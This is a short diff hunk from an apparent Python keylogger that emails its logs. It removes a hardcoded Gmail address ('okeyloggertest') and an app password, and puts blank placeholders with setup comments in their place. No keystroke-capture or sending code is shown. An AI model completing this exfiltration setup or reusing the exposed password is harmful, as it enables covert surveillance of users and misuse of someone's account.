@@ -3,9 +3,9 @@ import smtplib
 from email.mime.text import MIMEText
 from threading import Thread
 
-EMAIL_ORIGEM = "okeyloggertest@gmail.com"
-EMAIL_DESTINO = "okeyloggertest@gmail.com"
-SENHA_EMAIL = "jbsk wwmr vurq eogg"
+EMAIL_ORIGEM = "" #email
+EMAIL_DESTINO = "" #outro email
+SENHA_EMAIL = "" # senha xxxx xxxx xxxx xxxx que o google gera (apppasswords)
 
 def enviar_email():
     global log
